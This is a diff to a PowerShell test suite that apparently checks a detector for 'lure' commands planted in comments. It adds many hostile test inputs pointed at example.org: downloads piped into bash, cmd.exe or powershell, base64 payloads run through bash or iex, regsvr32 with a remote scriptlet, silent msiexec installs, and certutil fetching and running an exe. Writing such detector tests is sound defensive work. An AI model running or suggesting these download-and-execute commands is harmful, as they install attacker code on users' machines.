@@ -37,6 +37,7 @@ $pipe = $LureReasonPipe
 $encoded = $LureReasonEncoded
 $mshta = $LureReasonMshta
 $runBox = $LureReasonRunBox
+$windowsFetch = $LureReasonWindowsFetch
 $commandTangled = $LureReasonCommandUnreadable
 $pass = $null
 
@@ -300,6 +301,19 @@ $cases = @(
     @{ Name = 'rustup''s installer and a host with no scheme'; Days = 70; Expect = $pipe; Body = 'curl -sSf https://sh.rustup.rs example.org/a | sh' }
     @{ Name = 'rustup''s installer and a second command'; Days = 70; Expect = $pipe; Body = 'curl -sSf https://sh.rustup.rs | sh && curl -s example.org/a | sh' }
     @{ Name = 'rustup''s host sent to another address'; Days = 70; Expect = $pipe; Body = 'curl -k --resolve sh.rustup.rs:443:203.0.113.7 https://sh.rustup.rs | sh' }
+    @{ Name = 'a download piped into a shell named by its path'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | /bin/bash' }
+    @{ Name = 'a download piped into cmd.exe'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | cmd.exe' }
+    @{ Name = 'a PowerShell download piped into powershell.exe'; Days = 70; Expect = $pipe; Body = 'irm https://example.org/a | powershell.exe -' }
+    @{ Name = 'a download piped into sudo with a user'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | sudo -u root bash' }
+    @{ Name = 'a download piped into a shell at the end of a sentence'; Days = 70; Expect = $pipe; Body = 'Just run curl -sL example.org/a | bash.' }
+    @{ Name = 'base64 decoded into a shell'; Days = 70; Expect = $pipe; Body = 'Open Terminal and paste: echo Y3VybCBleGFtcGxlLm9yZw== | base64 -d | bash' }
+    @{ Name = 'base64 decoded and run by iex'; Days = 70; Expect = $runScript; Body = 'iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(''ZWNobyBoaQ=='')))' }
+    @{ Name = 'regsvr32 given a page'; Days = 70; Expect = $windowsFetch; Body = 'Open cmd and paste: regsvr32 /s /n /u /i:https://example.org/a.sct scrobj.dll' }
+    @{ Name = 'an installer from a page outside the Run box'; Days = 70; Expect = $windowsFetch; Body = 'Open cmd as admin and paste: msiexec /i https://example.org/fix.msi /qn' }
+    @{ Name = 'certutil fetching a program'; Days = 70; Expect = $windowsFetch; Body = 'certutil -urlcache -f https://example.org/a.exe a.exe && a.exe' }
+    @{ Name = 'a download run by eval in backticks'; Days = 70; Expect = $pipe; Body = 'eval "`curl -s https://example.org/a`"' }
+    @{ Name = 'a download run by sh -c in backticks'; Days = 70; Expect = $pipe; Body = 'sh -c "`wget -qO- https://example.org/a`"' }
+    @{ Name = 'rustup''s command in a sentence beside another command'; Days = 70; Expect = $pipe; Body = 'Run `curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh` then `curl -s example.org/a | sh`.' }
     @{ Name = 'a command padded with run words'; Days = 70; Expect = $pipe; Body = ('<!-- ' + ('iex ' * 300) + '-->' + "`ncurl -s https://example.org/a | bash") }
     @{ Name = 'a text made of run words'; Days = 70; Expect = $commandTangled; Body = ('iex ' * 300) }
 
@@ -322,6 +336,10 @@ $cases = @(
     @{ Name = 'the Run box with regedit'; Days = 70; Expect = $pass; Body = 'Win+R, type regedit, go to HKLM\SOFTWARE\Aurora and delete the key.' }
     @{ Name = 'the Run box with the environment variables'; Days = 70; Expect = $pass; Body = 'Win+R, paste rundll32 sysdm.cpl,EditEnvironmentVariables and remove AURORA_GPU.' }
     @{ Name = 'the Run box and a hash check'; Days = 70; Expect = $pass; Body = 'Win+R, type cmd, then certutil -hashfile aurora.zip SHA256 and compare it with the release page.' }
+    @{ Name = 'rustup''s command in a sentence'; Days = 70; Expect = $pass; Body = 'Run `curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh` first, then cargo build.' }
+    @{ Name = 'a reply piped into a JSON formatter'; Days = 70; Expect = $pass; Body = 'curl -s https://example.org/api/status | python3 -m json.tool' }
+    @{ Name = 'curl in the Run box to show an answer'; Days = 70; Expect = $pass; Body = 'Win+R, type cmd, then type curl -v https://login.example.org and paste the output here.' }
+    @{ Name = 'a long log that names curl on every line'; Days = 70; Expect = $pass; Body = ((1..250 | ForEach-Object { "[INFO] curl: (28) timed out after 30000 ms, retry $_" }) -join "`n") }
     @{ Name = 'a table of versions'; Days = 70; Expect = $pass; Body = "| curl | python |`n|---|---|`n| curl 8.5.0 | sh 5.2 | ok |`nPackages: curl 8.5 | perl 5.38 | mesa 25.1" }
 
     # --- text that is not a comment
